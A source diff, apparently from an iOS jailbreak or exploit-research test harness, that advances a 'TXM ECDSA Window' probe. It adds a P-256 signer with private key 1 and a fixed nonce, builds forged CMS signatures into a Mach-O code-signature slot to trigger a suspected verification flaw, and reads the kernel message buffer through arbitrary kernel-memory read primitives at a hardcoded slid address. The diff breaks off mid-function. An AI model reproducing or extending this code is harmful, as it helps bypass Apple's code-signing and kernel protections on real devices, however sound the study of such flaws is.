@@ -1139,8 +1139,246 @@ static NSData *KPXT6RebuildSuperblobReplacingSlot(NSData *origSB, uint32_t slotT
     return out;
 }
 
-static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSArray<NSData *> *middleCerts,
-                                    BOOL appendOrigCerts, int zMode, NSData *contentForZ1, BOOL isTrig) {
+#pragma mark kp256 P-256 ECDSA sign (d=1 verified)
+
+static const uint64_t kp256_P256_P[4] = {
+    0xffffffffffffffffULL, 0x00000000ffffffffULL,
+    0x0000000000000000ULL, 0xffffffff00000001ULL
+};
+static const uint64_t kp256_P256_A[4] = {
+    0xfffffffffffffffcULL, 0x00000000ffffffffULL,
+    0x0000000000000000ULL, 0xffffffff00000001ULL
+};
+static const uint64_t kp256_P256_N[4] = {
+    0xf3b9cac2fc632551ULL, 0xbce6faada7179e84ULL,
+    0xffffffffffffffffULL, 0xffffffff00000000ULL
+};
+static const uint64_t kp256_P256_GX[4] = {
+    0xf4a13945d898c296ULL, 0x77037d812deb33a0ULL,
+    0xf8bce6e563a440f2ULL, 0x6b17d1f2e12c4247ULL
+};
+static const uint64_t kp256_P256_GY[4] = {
+    0xcbb6406837bf51f5ULL, 0x2bce33576b315eceULL,
+    0x8ee7eb4a7c0f9e16ULL, 0x4fe342e2fe1a7f9bULL
+};
+
+static int kp256_bn_cmp(const uint64_t *a, const uint64_t *b) {
+    for (int i = 3; i >= 0; i--) {
+        if (a[i] != b[i]) return a[i] < b[i] ? -1 : 1;
+    }
+    return 0;
+}
+
+static void kp256_bn_copy(uint64_t *r, const uint64_t *a) {
+    for (int i = 0; i < 4; i++) r[i] = a[i];
+}
+
+static void kp256_bn_sub_raw(uint64_t *r, const uint64_t *a, const uint64_t *b) {
+    uint64_t borrow = 0;
+    for (int i = 0; i < 4; i++) {
+        uint64_t ai = a[i];
+        uint64_t sub1 = b[i] + borrow;
+        uint64_t c1 = (sub1 < b[i]) ? 1 : 0;
+        uint64_t res = ai - sub1;
+        uint64_t c2 = (ai < sub1) ? 1 : 0;
+        r[i] = res;
+        borrow = c1 | c2;
+    }
+}
+
+static int kp256_bn_is_zero(const uint64_t *a) {
+    return (a[0] | a[1] | a[2] | a[3]) == 0;
+}
+
+static void kp256_mod_add(uint64_t *r, const uint64_t *a, const uint64_t *b, const uint64_t *m) {
+    uint64_t t[4], s[4];
+    uint64_t carry = 0;
+    for (int i = 0; i < 4; i++) {
+        __uint128_t v = (__uint128_t)a[i] + b[i] + carry;
+        t[i] = (uint64_t)v;
+        carry = (uint64_t)(v >> 64);
+    }
+    kp256_bn_sub_raw(s, t, m);
+    if (!carry && kp256_bn_cmp(t, m) < 0) {
+        kp256_bn_copy(r, t);
+    } else {
+        kp256_bn_copy(r, s);
+    }
+}
+
+static void kp256_mod_sub(uint64_t *r, const uint64_t *a, const uint64_t *b, const uint64_t *m) {
+    if (kp256_bn_is_zero(b)) {
+        kp256_bn_copy(r, a);
+        return;
+    }
+    uint64_t nb[4];
+    kp256_bn_sub_raw(nb, m, b);
+    kp256_mod_add(r, a, nb, m);
+}
+
+static void kp256_mod_mul(uint64_t *r, const uint64_t *a, const uint64_t *b, const uint64_t *m) {
+    uint64_t acc[4] = {0, 0, 0, 0};
+    uint64_t base[4];
+    kp256_bn_copy(base, a);
+    for (int i = 0; i < 256; i++) {
+        if ((b[i >> 6] >> (i & 63)) & 1ULL) {
+            uint64_t s[4];
+            kp256_mod_add(s, acc, base, m);
+            kp256_bn_copy(acc, s);
+        }
+        if (i != 255) {
+            uint64_t d[4];
+            kp256_mod_add(d, base, base, m);
+            kp256_bn_copy(base, d);
+        }
+    }
+    kp256_bn_copy(r, acc);
+}
+
+static void kp256_mod_inv(uint64_t *r, const uint64_t *a, const uint64_t *m) {
+    uint64_t exp[4], base[4], acc[4] = {1, 0, 0, 0}, t[4];
+    uint64_t two[4] = {2, 0, 0, 0};
+    kp256_bn_sub_raw(exp, m, two);
+    kp256_bn_copy(base, a);
+    for (int i = 255; i >= 0; i--) {
+        kp256_mod_mul(t, acc, acc, m);
+        kp256_bn_copy(acc, t);
+        if ((exp[i >> 6] >> (i & 63)) & 1ULL) {
+            kp256_mod_mul(t, acc, base, m);
+            kp256_bn_copy(acc, t);
+        }
+    }
+    kp256_bn_copy(r, acc);
+}
+
+typedef struct {
+    uint64_t X[4], Y[4];
+    int inf;
+} kp256_P256P;
+
+static void kp256_affine_double(kp256_P256P *p, const uint64_t *modp) {
+    if (p->inf || kp256_bn_is_zero(p->Y)) {
+        p->inf = 1;
+        return;
+    }
+    uint64_t t1[4], t2[4], t3[4], lam[4], denom[4], dinv[4], x3[4], y3[4], twox[4];
+    kp256_mod_mul(t1, p->X, p->X, modp);
+    kp256_mod_add(t2, t1, t1, modp);
+    kp256_mod_add(t3, t2, t1, modp);
+    kp256_mod_add(t1, t3, kp256_P256_A, modp);  // 3*X^2 + a
+    kp256_mod_add(denom, p->Y, p->Y, modp);
+    kp256_mod_inv(dinv, denom, modp);
+    kp256_mod_mul(lam, t1, dinv, modp);
+    kp256_mod_add(twox, p->X, p->X, modp);
+    kp256_mod_mul(x3, lam, lam, modp);
+    kp256_mod_sub(x3, x3, twox, modp);
+    kp256_mod_sub(t1, p->X, x3, modp);
+    kp256_mod_mul(t2, lam, t1, modp);
+    kp256_mod_sub(y3, t2, p->Y, modp);
+    kp256_bn_copy(p->X, x3);
+    kp256_bn_copy(p->Y, y3);
+    p->inf = 0;
+}
+
+static void kp256_affine_add_affine(kp256_P256P *p, const uint64_t *qx, const uint64_t *qy, const uint64_t *modp) {
+    if (p->inf) {
+        kp256_bn_copy(p->X, qx);
+        kp256_bn_copy(p->Y, qy);
+        p->inf = 0;
+        return;
+    }
+    if (kp256_bn_cmp(p->X, qx) == 0) {
+        if (kp256_bn_cmp(p->Y, qy) == 0) {
+            kp256_affine_double(p, modp);
+        } else {
+            p->inf = 1;
+        }
+        return;
+    }
+    uint64_t num[4], den[4], dinv[4], lam[4], t[4], x3[4], y3[4];
+    kp256_mod_sub(num, qy, p->Y, modp);
+    kp256_mod_sub(den, qx, p->X, modp);
+    kp256_mod_inv(dinv, den, modp);
+    kp256_mod_mul(lam, num, dinv, modp);
+    (void)t;
+
+    kp256_mod_mul(x3, lam, lam, modp);
+    kp256_mod_sub(x3, x3, p->X, modp);
+    kp256_mod_sub(x3, x3, qx, modp);
+    kp256_mod_sub(t, p->X, x3, modp);
+    kp256_mod_mul(t, lam, t, modp);
+    kp256_mod_sub(y3, t, p->Y, modp);
+    kp256_bn_copy(p->X, x3);
+    kp256_bn_copy(p->Y, y3);
+    p->inf = 0;
+}
+
+static void kp256_p256_base_mul(uint64_t *outx, uint64_t *outy, const uint64_t *k, const uint64_t *modp) {
+    kp256_P256P R;
+    memset(&R, 0, sizeof(R));
+    R.inf = 1;
+    for (int i = 255; i >= 0; i--) {
+        kp256_affine_double(&R, modp);
+        if ((k[i >> 6] >> (i & 63)) & 1ULL) {
+            kp256_affine_add_affine(&R, kp256_P256_GX, kp256_P256_GY, modp);
+        }
+    }
+    kp256_bn_copy(outx, R.X);
+    kp256_bn_copy(outy, R.Y);
+}
+
+static int kp256_kptx_p256_ecdsa_sign(const uint8_t *zhash, const uint8_t *priv_d, uint8_t *out_r, uint8_t *out_s) {
+    uint64_t z[4] = {0, 0, 0, 0}, d_priv[4] = {0, 0, 0, 0};
+    for (int i = 0; i < 32; i++) {
+        int limb = 3 - (i >> 3);
+        int sh = (7 - (i & 7)) * 8;
+        z[limb] |= ((uint64_t)zhash[i]) << sh;
+        d_priv[limb] |= ((uint64_t)priv_d[i]) << sh;
+    }
+    if (kp256_bn_cmp(z, kp256_P256_N) >= 0) {
+        uint64_t t[4];
+        kp256_bn_sub_raw(t, z, kp256_P256_N);
+        kp256_bn_copy(z, t);
+    }
+    uint64_t k[4] = {
+        0x4c3d2e1f80796a5bULL, 0x2f6b8c91a4d3e5f7ULL,
+        0x6a09e667f3bcc909ULL, 0x510e527fade682d1ULL
+    };
+    for (int attempt = 0; attempt < 8; attempt++) {
+        uint64_t rx[4], ry[4], r[4], rd[4], sum[4], kinv[4], s[4];
+        kp256_p256_base_mul(rx, ry, k, kp256_P256_P);
+        kp256_bn_copy(r, rx);
+        if (kp256_bn_cmp(r, kp256_P256_N) >= 0) {
+            uint64_t t[4];
+            kp256_bn_sub_raw(t, r, kp256_P256_N);
+            kp256_bn_copy(r, t);
+        }
+        if (kp256_bn_is_zero(r)) {
+            k[0]++;
+            continue;
+        }
+        kp256_mod_mul(rd, r, d_priv, kp256_P256_N);
+        kp256_mod_add(sum, z, rd, kp256_P256_N);
+        kp256_mod_inv(kinv, k, kp256_P256_N);
+        kp256_mod_mul(s, kinv, sum, kp256_P256_N);
+        if (kp256_bn_is_zero(s)) {
+            k[0]++;
+            continue;
+        }
+        for (int i = 0; i < 32; i++) {
+            int limb = 3 - (i >> 3);
+            int sh = (7 - (i & 7)) * 8;
+            out_r[i] = (uint8_t)(r[limb] >> sh);
+            out_s[i] = (uint8_t)(s[limb] >> sh);
+        }
+        return 1;
+    }
+    return 0;
+}
+
+static NSData *KPXT6BuildECSignerCMSMode(NSData *origCMS, NSData *signerCertDER, NSArray<NSData *> *middleCerts,
+                                         BOOL appendOrigCerts, int zMode, NSData *contentForZ1, BOOL isTrig,
+                                         int sigMode, BOOL keepOrigSID, BOOL keepOrigCerts) {
     NSDictionary *scd = KPXT4ExtractCertDict(signerCertDER);
     if (!scd) return nil;
     NSMutableArray<NSData *> *origG = nil;
@@ -1181,16 +1419,25 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
     NSMutableArray<NSValue *> *siCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, siSp.contentOff, siSp.contentLen, siCh) || siCh.count < 5) return nil;
 
-    KPDerSpan verSp, digSp;
+    KPDerSpan verSp, digSp, sidOrigSp;
     if (!KPDerReadSpan(b, total, [siCh[0] rangeValue].location, &verSp) || verSp.tag != 0x02) return nil;
+    if (!KPDerReadSpan(b, total, [siCh[1] rangeValue].location, &sidOrigSp)) return nil;
     if (!KPDerReadSpan(b, total, [siCh[2] rangeValue].location, &digSp) || digSp.tag != 0x30) return nil;
     NSData *verTLV = [NSData dataWithBytes:b + verSp.tlvOff length:verSp.tlvLen];
+    NSData *origSidTLV = [NSData dataWithBytes:b + sidOrigSp.tlvOff length:sidOrigSp.tlvLen];
     NSMutableArray<NSValue *> *digCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, digSp.contentOff, digSp.contentLen, digCh) || digCh.count == 0) return nil;
     KPDerSpan digOidSp;
     if (!KPDerReadSpan(b, total, [digCh[0] rangeValue].location, &digOidSp) || digOidSp.tag != 0x06) return nil;
     NSData *digOIDData = [NSData dataWithBytes:b + digOidSp.contentOff length:digOidSp.contentLen];
     NSData *origDigAlgTLV = [NSData dataWithBytes:b + digSp.tlvOff length:digSp.tlvLen];
+
+    NSInteger sigChildIdx = -1;
+    for (NSUInteger i = 0; i < siCh.count; i++) {
+        KPDerSpan sp;
+        if (KPDerReadSpan(b, total, [siCh[i] rangeValue].location, &sp) && sp.tag == 0x04) sigChildIdx = (NSInteger)i;
+    }
+    if (sigChildIdx < 1) return nil;
 
     int hashKind = 0;
     NSData *sigAlgOIDBytes = nil;
@@ -1209,8 +1456,8 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
         signedAttrsSet = KPDerMakeTLV(0x31, b + sp3.contentOff, sp3.contentLen);
     }
 
-    NSData *intR = nil;
-    if (isTrig) {
+    NSData *intR = nil, *intS = nil;
+    if (isTrig || sigMode == 1) {
         NSData *toHash = nil;
         if (zMode == 0) {
             toHash = signedAttrsSet ?: (eContent.length ? eContent : contentForZ1);
@@ -1224,30 +1471,52 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
         size_t takeLen = MIN(dlen, (size_t)32);
         uint8_t zmod[32];
         KPXT4DigestModQ(digest, takeLen, kXT4Q256, sizeof(kXT4Q256), zmod);
-        intR = KPXT4DerMakeBigInt(zmod, 32);
+        if (sigMode == 1) {
+            uint8_t r32[32], s32[32];
+            uint8_t dOne[32] = {0};
+            dOne[31] = 1;
+            if (!kp256_kptx_p256_ecdsa_sign(zmod, dOne, r32, s32)) return nil;
+            intR = KPXT4DerMakeBigInt(r32, 32);
+            intS = KPXT4DerMakeBigInt(s32, 32);
+        } else {
+            intR = KPXT4DerMakeBigInt(zmod, 32);
+            intS = intR;
+        }
     } else {
         uint8_t oneB = 1;
         intR = KPXT4DerMakeBigInt(&oneB, 1);
+        intS = intR;
     }
-    if (!intR) return nil;
+    if (!intR || !intS) return nil;
     NSMutableData *rsBody = [NSMutableData dataWithData:intR];
-    [rsBody appendData:intR];
+    [rsBody appendData:intS];
     NSData *sigSeq = KPDerMakeTLV(0x30, (const uint8_t *)rsBody.bytes, rsBody.length);
     NSData *sigOctet = KPDerMakeTLV(0x04, (const uint8_t *)sigSeq.bytes, sigSeq.length);
 
-    NSData *issTLV = scd[@"issuer"];
-    NSData *serTLV = scd[@"serial"];
-    NSMutableData *sidBody = [NSMutableData dataWithData:issTLV];
-    [sidBody appendData:serTLV];
-    NSData *newSID = KPDerMakeTLV(0x30, (const uint8_t *)sidBody.bytes, sidBody.length);
-
     NSMutableData *siBody = [NSMutableData data];
-    [siBody appendData:verTLV];
-    [siBody appendData:newSID];
-    [siBody appendData:origDigAlgTLV];
-    if (signedAttrsTLV) [siBody appendData:signedAttrsTLV];
-    [siBody appendData:sigAlgTLV];
-    [siBody appendData:sigOctet];
+    if (keepOrigSID) {
+        for (NSUInteger i = 0; i < siCh.count; i++) {
+            NSRange r = [siCh[i] rangeValue];
+            if ((NSInteger)i == sigChildIdx) {
+                [siBody appendData:sigOctet];
+            } else {
+                [siBody appendBytes:b + r.location length:r.length];
+            }
+        }
+    } else {
+        NSData *issTLV = scd[@"issuer"];
+        NSData *serTLV = scd[@"serial"];
+        NSMutableData *sidBody = [NSMutableData dataWithData:issTLV];
+        [sidBody appendData:serTLV];
+        NSData *newSID = KPDerMakeTLV(0x30, (const uint8_t *)sidBody.bytes, sidBody.length);
+
+        [siBody appendData:verTLV];
+        [siBody appendData:newSID];
+        [siBody appendData:origDigAlgTLV];
+        if (signedAttrsTLV) [siBody appendData:signedAttrsTLV];
+        [siBody appendData:sigAlgTLV];
+        [siBody appendData:sigOctet];
+    }
     NSData *newSI = KPDerMakeTLV(0x30, (const uint8_t *)siBody.bytes, siBody.length);
     NSData *newSignerInfos = KPDerMakeTLV(0x31, (const uint8_t *)newSI.bytes, newSI.length);
 
@@ -1265,7 +1534,10 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
         NSRange r = [sdCh[i] rangeValue];
         KPDerSpan sp;
         if (!KPDerReadSpan(b, total, r.location, &sp)) return nil;
-        if (sp.tag == 0xa0 && !replacedCerts) {
+        if (keepOrigSID && keepOrigCerts) {
+            if ((NSInteger)i == siIdx) [sdBody appendData:newSignerInfos];
+            else [sdBody appendBytes:b + r.location length:r.length];
+        } else if (sp.tag == 0xa0 && !replacedCerts) {
             [sdBody appendData:certsA0];
             replacedCerts = YES;
         } else if ((NSInteger)i == siIdx) {
@@ -1278,7 +1550,7 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
             [sdBody appendBytes:b + r.location length:r.length];
         }
     }
-    if (!replacedCerts) [sdBody appendData:certsA0];
+    if (!replacedCerts && !(keepOrigSID && keepOrigCerts)) [sdBody appendData:certsA0];
     NSData *newSD = KPDerMakeTLV(0x30, (const uint8_t *)sdBody.bytes, sdBody.length);
     NSData *newA0 = KPDerMakeTLV(0xa0, (const uint8_t *)newSD.bytes, newSD.length);
 
@@ -1299,6 +1571,11 @@ static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSA
     }
     if (!ciReplaced) [ciBody appendData:newA0];
     return KPDerMakeTLV(0x30, (const uint8_t *)ciBody.bytes, ciBody.length);
+}
+
+static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSArray<NSData *> *middleCerts,
+                                    BOOL appendOrigCerts, int zMode, NSData *contentForZ1, BOOL isTrig) {
+    return KPXT6BuildECSignerCMSMode(origCMS, signerCertDER, middleCerts, appendOrigCerts, zMode, contentForZ1, isTrig, 0, NO, NO);
 }
 
 static NSData *KPXT6PatchMachoCSRegion(NSData *origMacho, NSData *newSB, uint32_t dataOffAbs, uint32_t dataSize, BOOL *okOut) {
@@ -1359,6 +1636,20 @@ static NSData *KPXT6ReplaceSlotInPlace(NSData *origSB, uint32_t slotType, NSData
         }
     }
     return nil;
+}
+
+static NSData *KPXT6MachoWithCSBlob(NSData *srcMacho, NSData *origSB, uint32_t csDataOff, uint32_t csDataSize, NSData *cms, NSUInteger *outWrapLen) {
+    if (!cms || !cms.length) {
+        if (outWrapLen) *outWrapLen = 0;
+        return nil;
+    }
+    NSData *wrap = KPXT6MakeBlobWrapper(cms);
+    if (outWrapLen) *outWrapLen = wrap.length;
+    NSData *sb = KPXT6ReplaceSlotInPlace(origSB, 0x10000, wrap, NULL, NULL);
+    if (!sb) return nil;
+    BOOL mok = NO;
+    NSData *m = KPXT6PatchMachoCSRegion(srcMacho, sb, csDataOff, csDataSize, &mok);
+    return (mok && m) ? m : nil;
 }
 
 static NSData *KPXT6PatchCodeDirIdentSameLen(NSData *srcMacho, uint32_t csDataOff, NSString *newIdent, NSString **outOldIdent) {
@@ -1424,89 +1715,79 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
         [buf setString:@""];
     }
 }
-static NSString *KPXT6ReadKernelMsgbuf(KPRSession *ls, KPXTLd *ldCtx, uint64_t setjmpFn, int64_t fnAdjust, uint64_t lbuf, NSString *docsDir, BOOL logResult) {
-    if (!ls || !ldCtx || !ls->havePending) return nil;
-    NSMutableString *srep = [[NSMutableString alloc] init];
-    uint64_t nameAddr = lbuf + 0x7000;
-    uint64_t outBuf = lbuf + 0x44000;
-    uint64_t lenSlot = lbuf + 0x68000;
-    size_t cap = 0x20000;
-    NSString *kmsgFile = [docsDir stringByAppendingPathComponent:@"txm65_kmsg.bin"];
+typedef struct {
+    uint64_t msgP, dataP;
+    uint32_t size, wIdx;
+    BOOL ok;
+} KPXT6KMsgRing;
 
-    BOOL preOK = [[NSData data] writeToFile:kmsgFile atomically:NO];
-    chmod(kmsgFile.fileSystemRepresentation, 0644);
-
-    uint64_t memsetFn = KPRTargetFn(KPRFnAddr("memset"), fnAdjust);
-    uint64_t sysctlFn = KPRTargetFn(KPRFnAddr("sysctlbyname"), fnAdjust);
-    if (!memsetFn || !sysctlFn) {
-        unlink(kmsgFile.fileSystemRepresentation);
-        KPXT6FlushBuf(srep);
-        return nil;
+static BOOL KPXT6KMsgReadInfo(KPXT6KMsgRing *out, uint64_t slide) {
+    if (!out) return NO;
+    memset(out, 0, sizeof(*out));
+    uint64_t gVA = 0xfffffff00b2ee748ULL + slide;
+    uint64_t msgP = KPRReadKObjPtr(gVA);
+    uint32_t size = 0, wIdx = 0;
+    uint64_t dataP = 0;
+    if (msgP) {
+        KPRRead32(msgP + 4, &size);
+        KPRRead32(msgP + 8, &wIdx);
+        dataP = KPRReadKObjPtr(msgP + 0x10);
     }
-
-    KPRPlantString(ls, setjmpFn, nameAddr, "kern.msgbuf", srep, "msgb.name");
-    uint64_t ma[3] = { outBuf, 0, (uint64_t)cap };
-    uint64_t mr = 0;
-    KPRSessionCall(ls, memsetFn, ma, 3, NULL, 0, 6000, &mr, srep, "msgb.memset");
-    uint64_t initLen = (uint64_t)cap;
-    KPRPlantBytes(ls, setjmpFn, lenSlot, &initLen, sizeof(initLen), srep, "msgb.initlen");
-    uint64_t sa[5] = { nameAddr, outBuf, lenSlot, 0, 0 };
-    uint64_t sr = 0;
-    BOOL callOK = KPRSessionCall(ls, sysctlFn, sa, 5, NULL, 0, 15000, &sr, srep, "msgb.sysctlbyname");
-    KPXT6FlushBuf(srep);
-
-    if (!callOK || !ls->havePending) {
-        unlink(kmsgFile.fileSystemRepresentation);
-        return nil;
+    if (msgP && dataP && size >= 1024 && size <= 0x1000000) {
+        if (wIdx >= size) wIdx = wIdx % size;
+        out->msgP = msgP; out->dataP = dataP; out->size = size; out->wIdx = wIdx; out->ok = YES;
+        return YES;
     }
-    int32_t sysRet = KPRRetInt32(sr);
+    return NO;
+}
 
-    uint64_t pathP = ldCtx->bufBase + 0x10000;
-    size_t off = 0;
-    int32_t fd = -1;
-    BOOL wOK = NO;
-    if (KPRPlantString(ls, setjmpFn, pathP, kmsgFile.UTF8String, srep, "msgb.wp")) {
-        uint64_t oa[3] = { pathP, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 };
-        uint64_t oraw = 0;
-        if (KPRSessionCall(ls, ldCtx->openFn, oa, 3, NULL, 0, 6000, &oraw, srep, "msgb.wopen")) {
-            fd = KPRRetInt32(oraw);
-            if (fd >= 0) {
-                while (off < cap) {
-                    uint64_t wa[3] = { (uint64_t)(int64_t)fd, outBuf + off, (uint64_t)(cap - off) };
-                    uint64_t wr = 0;
-                    if (!KPRSessionCall(ls, ldCtx->writeFn, wa, 3, NULL, 0, 8000, &wr, srep, "msgb.wwrite")) break;
-                    int64_t wn = (int64_t)(int32_t)KPRRetInt32(wr);
-                    if (wn <= 0) break;
-                    off += (size_t)wn;
-                }
-                uint64_t ca[1] = { (uint64_t)(int64_t)fd };
-                uint64_t cr = 0;
-                KPRSessionCall(ls, ldCtx->closeFn, ca, 1, NULL, 0, 5000, &cr, srep, "msgb.wclose");
-                wOK = (off == cap);
-            }
-        }
-    }
-    KPXT6FlushBuf(srep);
+static NSData *KPXT6KMsgReadSlice(uint64_t dataP, uint32_t size, uint32_t startIdx, uint32_t len) {
+    if (!dataP || !size || !len) return [NSData data];
+    if (len > size) len = size;
+    startIdx = startIdx % size;
+    uint8_t *tmp = (uint8_t *)malloc(len);
+    if (!tmp) return nil;
+    uint32_t first = MIN(len, size - startIdx);
+    uint32_t second = len - first;
+    BOOL ok1 = KPRReadBuf(dataP + startIdx, tmp, first);
+    BOOL ok2 = second ? KPRReadBuf(dataP, tmp + first, second) : YES;
+    NSData *out = (ok1 && ok2) ? [NSData dataWithBytes:tmp length:len] : nil;
+    free(tmp);
+    return out;
+}
 
-    NSData *raw = wOK ? [NSData dataWithContentsOfFile:kmsgFile] : nil;
-    unlink(kmsgFile.fileSystemRepresentation);
-    if (!wOK || !raw.length) {
-        if (logResult) {
-            KPXT4Out(nil, @"msgbuf snapshot FAIL wOK=%d off=%lu sysRet=%d rawLen=%lu fd=%d preOK=%d",
-                     wOK, (unsigned long)off, sysRet, (unsigned long)raw.length, fd, preOK);
-        }
-        return nil;
+static NSString *KPXT6KMsgCleanText(NSData *raw) {
+    if (!raw.length) return @"";
+    const uint8_t *b = (const uint8_t *)raw.bytes;
+    uint8_t *dst = (uint8_t *)malloc(raw.length + 1);
+    if (!dst) return nil;
+    size_t n = 0;
+    for (size_t i = 0; i < raw.length; i++) {
+        uint8_t c = b[i];
+        if (c == '\n') { dst[n++] = c; continue; }
+        if (c >= 0x20 && c <= 0x7e) dst[n++] = c;
     }
-    const uint8_t *rp = (const uint8_t *)raw.bytes;
-    size_t maxL = MIN(raw.length, cap);
-    size_t len = strnlen((const char *)rp, maxL);
-    NSString *s = [[NSString alloc] initWithBytes:rp length:len encoding:NSUTF8StringEncoding];
-    if (!s) s = [[NSString alloc] initWithBytes:rp length:len encoding:NSISOLatin1StringEncoding];
-    if (logResult) {
-        KPXT4Out(nil, @"msgbuf snapshot: sysRet=%d rawLen=%lu textLen=%lu nonEmpty=%d",
-                 sysRet, (unsigned long)raw.length, (unsigned long)len, (s.length > 0));
+    NSString *s = [[NSString alloc] initWithBytes:dst length:n encoding:NSASCIIStringEncoding];
+    free(dst);
+    return [s stringByTrimmingCharactersInSet:NSCharacterSet.whitespaceAndNewlineCharacterSet] ?: @"";
+}
+
+static NSString *KPXT6KMsgDelta(const KPXT6KMsgRing *a, const KPXT6KMsgRing *b, uint32_t *outBytes) {
+    if (outBytes) *outBytes = 0;
+    if (!a || !b || !a->ok || !b->ok || a->dataP != b->dataP || a->size != b->size) return nil;
+    uint32_t size = b->size;
+    uint32_t s0 = a->wIdx, s1 = b->wIdx;
+    if (s0 == s1) return @"";
+    uint32_t dlen = (s1 > s0) ? (s1 - s0) : ((size - s0) + s1);
+    uint32_t cap = 2048;
+    if (dlen > cap) {
+        s0 = (s1 + size - cap) % size;
+        dlen = cap;
     }
-    return s ?: @"";
+    if (outBytes) *outBytes = dlen;
+    NSData *raw = KPXT6KMsgReadSlice(b->dataP, size, s0, dlen);
+    if (!raw) return nil;
+    return KPXT6KMsgCleanText(raw);
 }
 static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
     if (!curSnap.length) return @"(msgbuf unavailable)";
@@ -1538,22 +1819,22 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
     self = [super init];
     if (self) {
         _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM ECDSA Window L<4 v6.5";
-        _subtitle = @"24A446 in-place cs_blob slot 0x10000 CMS exec matrix (prov fixed) + fixed kernel msgbuf capture.";
+        _title = @"TXM ECDSA Window L<4 v6.6";
+        _subtitle = @"24A446 cs 0x10000 valid-ECDSA/TRIG + orig-sid sigonly pairs + direct KRW msgbuf delta.";
         _icon = @"exclamationmark.shield.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
         _lastRunPassed = NO;
-        _statusSummary = @"Not run (v6.5 in-place + kmsg)";
+        _statusSummary = @"Not run (v6.6 valid/trig/sigonly + KRW kmsg)";
     }
     return self;
 }
 
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v6.5";
+    self.statusSummary = @"Running v6.6";
     NSMutableString *report = [NSMutableString string];
-    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6.5 marker=%s ===\n", "txm6-v6"]];
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6.6 marker=%s ===\n", "txm6-v7"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -1637,7 +1918,7 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
              (unsigned long)srcMacho.length, (unsigned long)origCMS.length, profOK, locOK, csDataSize, sbOK,
              (unsigned long)origCSBlobCMS.length, (unsigned long)origCDBlob.length, (unsigned long)origCSBlobWrapper.length);
     if (!profOK || !srcMacho.length || !infoData.length || !sbOK || !origCSBlobCMS.length || !origCDBlob.length) {
-        KPXT4Out(report, @"VERDICT: V65_SRC_OR_CSBLOB_INVALID");
+        KPXT4Out(report, @"VERDICT: V66_SRC_OR_CSBLOB_INVALID");
         self.statusSummary = @"src/csblob invalid";
         return report;
     }
@@ -1646,88 +1927,73 @@ static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
     NSData *cSafe = KPXTBlob(kXT_CERT_S_SAFE, sizeof(kXT_CERT_S_SAFE));
     NSData *cTrig = KPXTBlob(kXT_CERT_S_TRIG, sizeof(kXT_CERT_S_TRIG));
 
-    // Build in-place patched cs_blob Mach-O images (original index offsets & superblob.length preserved!)
-    NSMutableArray<NSDictionary *> *cscmsMachos = [NSMutableArray array];
-    NSArray<NSString *> *csLabels = @[@"cs-sa", @"cs-cd"];
+    // Build v6.6 in-place cs_blob slot 0x10000 variants (compact sc signed / trig, sigonly original sid+certs)
+    NSMutableArray<NSDictionary *> *v66Variants = [NSMutableArray array];
     NSMutableArray<NSData *> *origCSG = nil;
     KPXTExtractGenuineCertsAndUUID(origCSBlobCMS, &origCSG, nil, nil);
-    for (NSUInteger vi = 0; vi < csLabels.count; vi++) {
-        int zMode = (vi == 0) ? 0 : 1;
-        NSString *baseLabel = csLabels[vi];
-        for (int t = 0; t < 2; t++) {
-            BOOL isTrig = (t == 1);
-            NSData *sc = isTrig ? cTrig : cSafe;
-            NSData *cmsCompact = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, NO, zMode, origCDBlob, isTrig);
-            NSData *cmsFull = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, YES, zMode, origCDBlob, isTrig);
-            NSString *lbl = [NSString stringWithFormat:@"%@-%@", baseLabel, isTrig ? @"TRIG" : @"SAFE"];
-            if (!cmsCompact || !cmsFull) {
-                KPXT4Out(report, @"[%@] cs CMS build FAILED", lbl);
-                continue;
-            }
-            NSString *errC = KPXT6SelfCheckECMS(cmsCompact, sc, 1, nil);
-            if (errC) {
-                KPXT4Out(report, @"[%@] compact self-check failed: %@", lbl, errC);
-                continue;
-            }
-            NSData *wrapC = KPXT6MakeBlobWrapper(cmsCompact);
-            NSData *wrapF = KPXT6MakeBlobWrapper(cmsFull);
-            NSData *sbC = KPXT6ReplaceSlotInPlace(origSB, 0x10000, wrapC, NULL, NULL);
-            NSData *sbF = KPXT6ReplaceSlotInPlace(origSB, 0x10000, wrapF, NULL, NULL);
-            KPXT4Out(report, @"[%@] in-place wrap compact=%lu (origSlot=%lu) sbC=%d fullWrap=%lu sbF=%d",
-                     lbl, (unsigned long)wrapC.length, (unsigned long)origCSBlobWrapper.length, sbC != nil,
-                     (unsigned long)wrapF.length, sbF != nil);
-            if (sbC) {
-                BOOL mok = NO;
